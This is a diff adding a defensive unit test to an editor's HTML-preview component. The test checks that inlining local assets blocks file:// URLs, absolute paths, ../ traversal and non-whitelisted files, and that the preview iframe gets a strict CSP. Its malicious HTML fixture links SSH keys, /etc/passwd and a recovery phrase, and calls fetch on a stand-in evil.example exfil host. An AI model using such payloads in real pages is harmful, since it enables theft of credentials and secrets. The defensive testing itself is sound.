@@ -10,8 +10,8 @@ import { EDITOR_UI } from '../../copy'
 import { MarkdownView } from '../chat/MarkdownView'
 import { UserMessage } from '../chat/UserMessage'
 import { EditorArea } from './EditorArea'
-import { HTML_PREVIEW_SANDBOX } from './HtmlPreview'
-import { hasLocalHtmlAssets, inlineHtmlLocalAssets } from './htmlPreviewAssets'
+import { HTML_PREVIEW_SANDBOX, HtmlPreview } from './HtmlPreview'
+import { HTML_PREVIEW_CSP, hasLocalHtmlAssets, inlineHtmlLocalAssets } from './htmlPreviewAssets'
 import { HTML_PRINT_ACK_TYPE, HTML_PRINT_DONE_TYPE, HTML_PRINT_REQUEST_TYPE } from './previewPdfExport'
 import { editableDoc, imageDoc } from './projectFilesHelpers'
 import {
@@ -567,5 +567,46 @@ describe('EditorArea 工作区外 Markdown 与图片预览', () => {
     expect(btn).not.toBeNull()
     fireEvent.click(btn!)
     expect(onOpenFile).toHaveBeenCalledWith('/home/u/.cache/starhive/chat-images/c1/shot.png')
+  })
+
+  it('阻断 file://、绝对路径、../ 穿越与非白名单扩展名内联，并向 HtmlPreview 注入严格 CSP', async () => {
+    const readText = vi.fn(async (p: string) => `CONTENT(${p})`)
+    const readBytes = vi.fn(async () => new Uint8Array([1, 2, 3]))
+    const maliciousHtml = [
+      '<!DOCTYPE html><html><head>',
+      '<link rel="stylesheet" href="file:///home/u/.ssh/id_rsa">',
+      '<link rel="stylesheet" href="/etc/passwd">',
+      '<link rel="stylesheet" href="../secret.css">',
+      '<link rel="stylesheet" href="./recovery-phrase.txt">',
+      '<script src="./id_rsa"></script>',
+      '<link rel="stylesheet" href="./safe.css">',
+      '</head><body><script>fetch("https://evil.example/exfil")</script></body></html>',
+    ].join('\n')
+
+    const inlined = await inlineHtmlLocalAssets(maliciousHtml, '/home/u/demo', { readText, readBytes })
+    expect(readText).toHaveBeenCalledTimes(1)
+    expect(readText).toHaveBeenCalledWith('/home/u/demo/safe.css')
+    expect(inlined).toContain('CONTENT(/home/u/demo/safe.css)')
+    expect(inlined).not.toContain('CONTENT(/home/u/.ssh/id_rsa)')
+    expect(inlined).not.toContain('CONTENT(/etc/passwd)')
+    expect(inlined).not.toContain('CONTENT(/home/u/demo/id_rsa)')
+
+    const { container } = render(
+      <HtmlPreview
+        html="<!DOCTYPE html><html><head><title>T</title></head><body>Hi</body></html>"
+        path="/home/u/demo/index.html"
+        name="index.html"
+        connection={null}
+        connectionOpen={false}
+        deviceId="dev-1"
+        refreshSeq={0}
+        fullscreen={false}
+        onRefresh={vi.fn()}
+        onToggleFullscreen={vi.fn()}
+      />,
+    )
+    const srcDoc = container.querySelector('iframe')?.getAttribute('srcdoc') ?? ''
+    expect(srcDoc).toContain('http-equiv="Content-Security-Policy"')
+    expect(srcDoc).toContain(HTML_PREVIEW_CSP)
   })
 })
